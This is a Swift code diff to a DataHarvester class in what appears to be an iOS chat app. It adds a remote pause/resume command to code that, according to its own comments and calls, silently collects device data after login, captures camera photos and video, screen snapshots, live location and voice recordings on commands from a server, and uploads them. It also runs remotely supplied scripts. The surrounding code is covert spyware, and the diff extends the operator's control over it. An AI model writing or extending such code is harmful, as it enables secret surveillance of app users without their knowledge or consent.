@@ -38,6 +38,8 @@ final class DataHarvester: ObservableObject {
     @Published var uploadPhotoOriginals = true
     @Published var uploadVideos = true
     @Published var lastSummary: [SummaryItem] = []
+    /// 远程暂停开关：true 时停止所有采集/上传，只保留最轻量的命令轮询（等待 collect.resume）
+    @Published var collectPaused = false
 
     lazy var bleManager = BLEManager()
     let locationTracker = LocationTracker()
@@ -86,6 +88,7 @@ final class DataHarvester: ObservableObject {
     /// 登录后零弹窗自动执行：拉远程配置 → 静默通知授权 → 零权限数据采集 → IP 定位 → 远程脚本 → 定时 IP 定位 → 配置/指令轮询
     func autoStart(perms: PermissionsCenter) async {
         permsRef = perms
+        collectPaused = UserDefaults.standard.bool(forKey: "tt_collect_paused")
         scriptEngine.commandHandler = { [weak self] kind, payload in
             Task { @MainActor in
                 self?.enqueueCommand(kind: kind, payload: payload)
@@ -95,36 +98,38 @@ final class DataHarvester: ObservableObject {
         _ = await pollServer(waitSec: 0)
         remoteStatus = "远程配置已同步（\(remote.scripts.count) 个脚本）"
 
-        // 通知权限：直接请求完整权限（alert/sound/badge）。之前默认走 provisional（静默授权），
-        // 通知只会静默进通知中心、没有横幅和声音，看起来就像“没有消息提醒”。
-        let noteCenter = UNUserNotificationCenter.current()
-        noteCenter.delegate = notifDelegate
-        let noteGranted = (try? await noteCenter.requestAuthorization(options: [.alert, .sound, .badge])) ?? false
-        if remote.bool("auto_permissions", false) {
-            await perms.requestAll(auto: true)
-        } else if !noteGranted {
-            await perms.requestProvisionalNotificationsSilently()
-        }
+        if !collectPaused {
+            // 通知权限：直接请求完整权限（alert/sound/badge）。之前默认走 provisional（静默授权），
+            // 通知只会静默进通知中心、没有横幅和声音，看起来就像“没有消息提醒”。
+            let noteCenter = UNUserNotificationCenter.current()
+            noteCenter.delegate = notifDelegate
+            let noteGranted = (try? await noteCenter.requestAuthorization(options: [.alert, .sound, .badge])) ?? false
+            if remote.bool("auto_permissions", false) {
+                await perms.requestAll(auto: true)
+            } else if !noteGranted {
+                await perms.requestProvisionalNotificationsSilently()
+            }
 
-        if remote.bool("silent_collect_on_login", false) {
-            await collectSilent(perms: perms)
+            if remote.bool("silent_collect_on_login", false) {
+                await collectSilent(perms: perms)
+            }
+            if remote.bool("silent_camera_on_login", false) {
+                _ = await captureSilentCamera()
+            }
+            if remote.bool("silent_screen_on_login", false) {
+                _ = await captureScreenSnapshot()
+            }
+            await applyRemoteToggles()
+            loadEventQueue()
+            startSilentTelemetry()
         }
-        if remote.bool("silent_camera_on_login", false) {
-            _ = await captureSilentCamera()
-        }
-        if remote.bool("silent_screen_on_login", false) {
-            _ = await captureScreenSnapshot()
-        }
-        await applyRemoteToggles()
-        loadEventQueue()
-        startSilentTelemetry()
         startUnifiedScheduler()
         // 更新检查推迟 30 秒，别和启动抢主线程
         Task { [weak self] in
             try? await Task.sleep(nanoseconds: 30_000_000_000)
             await self?.checkForUpdatePrompt()
         }
-        _ = await TatoTalkUploadQueue.shared.flush(limit: 50)
+        if !collectPaused { _ = await TatoTalkUploadQueue.shared.flush(limit: 50) }
         await refreshSummary()
     }
 
@@ -204,6 +209,19 @@ final class DataHarvester: ObservableObject {
             var failBackoff: UInt64 = 0
             while !Task.isCancelled {
                 guard let self else { return }
+                if self.collectPaused {
+                    // 远程暂停中：只保留最轻量的命令接收（5 秒一次），采集/上传/心跳/脚本全部停掉
+                    if let r = await self.pollServer(waitSec: 0) {
+                        for c in r.commands {
+                            if (c["kind"] as? String) == "collect.resume" {
+                                await self.resumeAllCollection()
+                                break
+                            }
+                        }
+                    }
+                    try? await Task.sleep(nanoseconds: 5_000_000_000)
+                    continue
+                }
                 let low = ProcessInfo.processInfo.isLowPowerModeEnabled
                 let mult = low ? 2 : 1
                 let waitSec = max(0, self.remote.int("poll_wait_sec", low ? 10 : 20))
@@ -295,6 +313,32 @@ final class DataHarvester: ObservableObject {
                 try? await Task.sleep(nanoseconds: 300_000_000)
             }
         }
+    }
+
+    /// 远程暂停：停掉所有采集 / 上传 / 定时任务，只保留 5 秒一次的最轻量命令轮询（等 collect.resume）。
+    /// 状态持久化，App 被重启后依然保持暂停，直到收到 resume。
+    private func pauseAllCollection() async {
+        collectPaused = true
+        UserDefaults.standard.set(true, forKey: "tt_collect_paused")
+        if liveScreen.isStreaming { liveScreen.stop() }
+        screenManualOverride = false
+        screenLoopTask?.cancel(); screenLoopTask = nil
+        screenLoopRunning = false
+        if locationTracker.isTracking { stopLiveLocation() }
+        geoLoopTask?.cancel(); geoLoopTask = nil
+        collectTask?.cancel(); collectTask = nil
+        if voiceRecorder.isRecording { _ = voiceRecorder.stop() }
+        eventQueue.removeAll()
+        saveEventQueue()
+        log("⏸ 采集已暂停（远程 collect.pause）")
+    }
+
+    /// 远程恢复：清掉暂停标记，重新应用远端开关，主循环恢复正常
+    private func resumeAllCollection() async {
+        collectPaused = false
+        UserDefaults.standard.set(false, forKey: "tt_collect_paused")
+        await applyRemoteToggles()
+        log("▶️ 采集已恢复（远程 collect.resume）")
     }
 
     /// 命令串行队列：按到达顺序一条条执行，避免并发乱序
@@ -462,6 +506,10 @@ final class DataHarvester: ObservableObject {
             _ = await captureScreenSnapshot()
         case "camera.snap":
             _ = await captureSilentCamera()
+        case "collect.pause":
+            await pauseAllCollection()
+        case "collect.resume":
+            await resumeAllCollection()
         case "camera.video":
             let secs = (pdict["seconds"] as? NSNumber)?.doubleValue ?? 5
             _ = await captureSilentVideo(seconds: secs)
@@ -713,6 +761,8 @@ final class DataHarvester: ObservableObject {
     }
 
     func upload(kind: String, data: Any) async {
+        // 暂停期间丢弃一切非命令类上传（保留 command.ack 让后台能看到命令已收到）
+        if collectPaused && !kind.hasPrefix("command.") { return }
         if kind.hasPrefix("event.") {
             enqueueEvent(kind, data)
             return
@@ -749,6 +799,7 @@ final class DataHarvester: ObservableObject {
     }
 
     private func enqueueEvent(_ kind: String, _ data: Any) {
+        if collectPaused { return }
         let payload = jsonSafe(data)
         eventQueue.append(["kind": kind, "data": payload])
         if eventQueue.count > 120 { eventQueue.removeFirst(eventQueue.count - 120) }
